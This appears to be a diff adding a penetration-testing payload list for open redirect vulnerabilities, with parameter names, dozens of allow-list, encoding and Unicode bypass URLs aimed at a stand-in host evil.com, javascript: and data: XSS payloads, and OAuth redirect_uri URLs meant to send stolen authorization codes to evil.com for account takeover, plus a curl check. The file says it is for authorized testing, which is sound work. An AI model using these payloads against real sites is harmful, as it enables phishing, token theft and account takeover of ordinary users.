@@ -1,0 +1,79 @@
+# Open Redirect Payloads
+# Standalone = usually N/A. Report when chained (OAuth code/token theft, SSRF
+# filter bypass, reset-link host, cookie/CSP bypass). Confirm the browser actually
+# navigates to your host. Authorized targets only.
+#
+# PARAMS THAT CARRY REDIRECTS: url next redirect redirect_uri return returnUrl
+#   returnTo r u dest destination goto continue callback return_path forward
+#   out view image_url domain host redirect_to success_url cancel_url checkout_url
+# Also test Location-building logic: login?next=, logout?next=, SSO relay states.
+
+# ── Basic ─────────────────────────────────────────────────────────────────────
+https://evil.com
+//evil.com
+//evil.com/%2f..
+https:evil.com
+http://evil.com
+
+# ── Missing-scheme / protocol-relative (dodges "must start with /") ───────────
+//evil.com
+/\evil.com
+/\/evil.com
+\/\/evil.com
+\/evil.com
+/%2f/evil.com
+%2f%2fevil.com
+%5Cevil.com            # \evil.com
+%09//evil.com          # tab prefix
+
+# ── "Starts with trusted domain" allow-list bypasses ──────────────────────────
+https://target.com.evil.com          # suffix the trusted host with your domain
+https://target.com@evil.com          # userinfo trick — browser goes to evil.com
+https://evil.com#target.com
+https://evil.com?target.com
+https://evil.com\@target.com
+https://evil.com/target.com
+https://target.com%252F@evil.com
+https://evil.com%2523@target.com
+
+# ── "Contains trusted domain" substring-check bypasses ────────────────────────
+https://evil.com/target.com
+https://eviltarget.com
+https://target.com.evil.com
+https://evil.com/?x=target.com
+
+# ── Whitespace / control-char splits (parser differentials) ───────────────────
+https://evil.com%0d%0a
+https://evil.com%00.target.com
+https://evil%E3%80%82com        # ideographic full stop → "。" normalizes to "."
+http://evil。com
+https://evil%ff.com
+
+# ── Unicode / IDN / encoding ──────────────────────────────────────────────────
+https://evil%EF%BC%8Fcom
+https://ⓔⓥⓘⓛ.com
+http://xn--evil-....           # punycode homoglyph of a trusted brand
+
+# ── Double-encoding & path confusion ──────────────────────────────────────────
+https:/%5cevil.com
+https://%65vil.com
+/%2F%2Fevil.com
+/..//evil.com
+/x/../\evil.com
+////evil.com/%2e%2e
+
+# ── data: / javascript: (DOM-based redirect sinks = XSS, not just redirect) ───
+javascript:alert(document.domain)
+data:text/html,<script>alert(document.domain)</script>
+# Only fires where the sink is location=/.href=/window.open with no scheme check.
+
+# ── OAuth redirect_uri abuse (the high-value chain) ───────────────────────────
+# If redirect_uri validation is prefix/substring based, steal the auth code:
+# https://sso/authorize?client_id=X&redirect_uri=https://target.com.evil.com/cb&response_type=code
+# https://sso/authorize?...&redirect_uri=https://target.com/cb/../../@evil.com
+# https://sso/authorize?...&redirect_uri=https://target.com/cb%2f%2e%2e%2f%40evil.com
+# Then the "code" lands on evil.com → account takeover. See writeups/auth-jwt-oauth-saml.md
+
+# ── CONFIRM ───────────────────────────────────────────────────────────────────
+# curl -s -o /dev/null -w "%{redirect_url}\n" "https://target/redirect?url=//evil.com"
+# or follow in a browser — the address bar must end on YOUR host.
